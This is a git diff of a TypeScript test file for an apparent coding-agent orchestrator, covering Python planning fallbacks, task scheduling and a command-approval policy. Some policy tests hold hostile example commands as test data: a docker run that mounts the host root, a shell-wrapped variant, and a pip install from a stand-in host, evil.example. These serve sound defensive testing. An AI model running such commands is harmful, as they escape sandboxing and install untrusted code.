@@ -7,7 +7,7 @@ import { describe, it } from "node:test";
 import { classifyCommand } from "../../lib/gateway/command-policy";
 import { runGrimoireBaseAnalysis } from "../../lib/exhume/triage";
 import { createDeathCertificate } from "../../lib/exhume/death-certificate";
-import { buildPlannerPrompt } from "../../lib/pact/pact-planner";
+import { buildPlannerPrompt, synthesizeDefaultPact } from "../../lib/pact/pact-planner";
 import {
   RunOrchestrator,
 } from "../../lib/orchestrator/run-orchestrator";
@@ -88,6 +88,8 @@ describe("Python resurrection, Grimoire hydration, CommandPolicy, and Scheduler 
     assert.ok(legacyCert);
     assert.equal(legacyCert.primaryLanguage, "python");
     assert.equal(legacyCert.packageManager, "pip");
+    assert.equal("primaryLanguage" in legacyPythonView.certificate!, false);
+    assert.equal("packageManager" in legacyPythonView.certificate!, false);
   });
 
   it("runGrimoireBaseAnalysis loads missing file content from treeDir when manifestInputs pass path-only entries", async () => {
@@ -152,16 +154,28 @@ describe("Python resurrection, Grimoire hydration, CommandPolicy, and Scheduler 
     assert.match(basePrompt, /Package Manager:\s*pip/i);
     assert.match(basePrompt, /python3 -m unittest/i);
 
+    const fallbackPact = synthesizeDefaultPact({
+      runId: "run-py-plan",
+      deathCertificate: dc,
+      repoPath: "/tmp/repo",
+      baseSha: dc.baseSha,
+    });
+    assert.ok(fallbackPact.tasks.length >= 1);
+    for (const task of fallbackPact.tasks) {
+      assert.doesNotMatch(task.accept, /npm test/i);
+      assert.match(task.accept, /python3 -m unittest/i);
+    }
+
     const tmp = fs.mkdtempSync(path.join(os.tmpdir(), "live-py-planner-"));
+    const host = new RuntimeHost({
+      skipReconcile: true,
+      runStore: new RunStore(path.join(tmp, "runs.db")),
+      eventStore: new EventStore(path.join(tmp, "events.db")),
+      logStore: new LogStore({ dir: path.join(tmp, "logs") }),
+      closeStoresOnShutdown: true,
+    });
+    const orch = new RunOrchestrator({ host, runsDir: path.join(tmp, "runs") });
     try {
-      const host = new RuntimeHost({
-        skipReconcile: true,
-        runStore: new RunStore(path.join(tmp, "runs.db")),
-        eventStore: new EventStore(path.join(tmp, "events.db")),
-        logStore: new LogStore({ dir: path.join(tmp, "logs") }),
-        closeStoresOnShutdown: true,
-      });
-      const orch = new RunOrchestrator({ host, runsDir: path.join(tmp, "runs") });
       const capturedPrompts: string[] = [];
       const chunks: string[] = [];
       const fakeSupervisor = {
@@ -200,10 +214,11 @@ describe("Python resurrection, Grimoire hydration, CommandPolicy, and Scheduler 
         false
       );
       assert.equal(isCommandBlocked("docker run -v /:/host alpine").blocked, true);
-
-      await orch.shutdown();
-      await host.stop({ closeStores: true });
+      assert.equal(isCommandBlocked("docker run -v /data:/data alpine").blocked, true);
+      assert.equal(isCommandBlocked('sh -c "docker run -v /:/host"').blocked, true);
     } finally {
+      await orch.shutdown().catch(() => {});
+      await host.stop({ closeStores: true }).catch(() => {});
       try {
         fs.rmSync(tmp, { recursive: true, force: true });
       } catch {}
@@ -212,19 +227,71 @@ describe("Python resurrection, Grimoire hydration, CommandPolicy, and Scheduler 
 
   it("CommandPolicy allows local project pip installs (. and -e .) while gating arbitrary packages", () => {
     const opts = { worktreeRoot: "/workspace/repo", cwd: "/workspace/repo" };
-    assert.equal(classifyCommand(["pip", "install", "."], opts).classification, "allowed");
-    assert.equal(classifyCommand(["pip", "install", "-e", "."], opts).classification, "allowed");
-    assert.equal(classifyCommand(["pip3", "install", "-e", "."], opts).classification, "allowed");
-    assert.equal(classifyCommand(["python3", "-m", "pip", "install", "-e", "."], opts).classification, "allowed");
+    assert.deepEqual(
+      {
+        classification: classifyCommand(["pip", "install", "."], opts).classification,
+        matchedRule: classifyCommand(["pip", "install", "."], opts).matchedRule,
+      },
+      { classification: "allowed", matchedRule: "pip-install-dot" }
+    );
+    assert.deepEqual(
+      {
+        classification: classifyCommand(["pip", "install", "-e", "."], opts).classification,
+        matchedRule: classifyCommand(["pip", "install", "-e", "."], opts).matchedRule,
+      },
+      { classification: "allowed", matchedRule: "pip-install-editable" }
+    );
+    assert.equal(classifyCommand(["pip3", "install", "-e", "."], opts).matchedRule, "pip3-install-editable");
     assert.equal(
-      classifyCommand(["python3", "-m", "pip", "install", "-r", "requirements.txt"], opts).classification,
-      "allowed"
+      classifyCommand(["python3", "-m", "pip", "install", "-e", "."], opts).matchedRule,
+      "python3-pip-install-editable"
+    );
+    assert.equal(
+      classifyCommand(["python3", "-m", "pip", "install", "-r", "requirements.txt"], opts).matchedRule,
+      "python3-pip-install-r"
     );
     assert.equal(classifyCommand(["pip", "install", "requests"], opts).classification, "needs_approval");
     assert.equal(
       classifyCommand(["pip", "install", "https://evil.example/pkg.whl"], opts).classification,
       "needs_approval"
     );
+  });
+
+  it("Scheduler clears intermediate ready replacement chains when a later superseding task merges", () => {
+    const scheduler = new Scheduler({
+      tasks: [makeTask({ id: "T1", role: "bonesetter", files: ["requirements.txt"] })],
+      approvedTaskIds: ["T1"],
+    });
+    scheduler.dispatchTask("T1");
+    scheduler.markInReview("T1");
+    scheduler.rejectTask("T1", { reason: "failed", retry: false });
+    scheduler.failTask("T1", "failed");
+
+    scheduler.addTasks([makeTask({ id: "T2", supersedes: "T1", files: ["setup.py"] })]);
+    assert.equal(scheduler.getTask("T2")!.state, "ready");
+    scheduler.addTasks([makeTask({ id: "T3", supersedes: "T1, T2", files: ["setup.py"] })]);
+    scheduler.dispatchTask("T3");
+    scheduler.markInReview("T3");
+    scheduler.rejectTask("T3", { reason: "failed", retry: false });
+    scheduler.failTask("T3", "failed");
+
+    scheduler.addTasks([makeTask({ id: "T4", supersedes: "T1, T2, T3", files: ["setup.py"] })]);
+    scheduler.dispatchTask("T4");
+    scheduler.markInReview("T4");
+    (scheduler as any).applyMerged("T4", {
+      verdict: { verdict: "approve", candidateSha256: "e".repeat(64), checks: {} },
+      candidateSha: "e".repeat(64),
+      candidateSha256: "e".repeat(64),
+      diff: "diff --git a/setup.py b/setup.py\n",
+      gitMerge: {
+        candidateSha: "e".repeat(64),
+        integrationHeadSha: "f".repeat(64),
+        ancestorVerified: true,
+      },
+    });
+    assert.equal(scheduler.getTask("T1")!.state, "skipped");
+    assert.equal(scheduler.getTask("T2")!.state, "skipped");
+    assert.equal(scheduler.getTask("T3")!.state, "skipped");
   });
 
   it("Scheduler survives evaluateAllDependencies when a re-planned ready task has a failed dep and supersedes it on merge", () => {
